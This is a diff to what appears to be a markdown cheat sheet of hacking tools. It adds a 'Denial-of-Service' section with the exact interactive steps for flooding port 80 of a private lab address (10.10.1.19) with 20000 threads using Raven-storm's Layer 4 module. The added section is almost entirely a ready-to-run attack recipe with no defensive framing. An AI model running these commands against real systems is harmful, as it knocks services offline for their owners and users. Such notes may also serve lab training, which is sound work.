@@ -367,6 +367,24 @@ ifconfig eth0 up
 ifconfig
 ```
 
+# Denial-of-Service
+
+## Linux
+
+Perform a DoS Attack using Raven-storm (Layer 4 module).
+
+```bash
+sudo rst
+l4
+
+ip 10.10.1.19
+port 80
+threads 20000
+run
+
+<ctrl+z>
+```
+
 # Tools with a lot of features and deserved a standalone page
 
 | Name | Child Page |
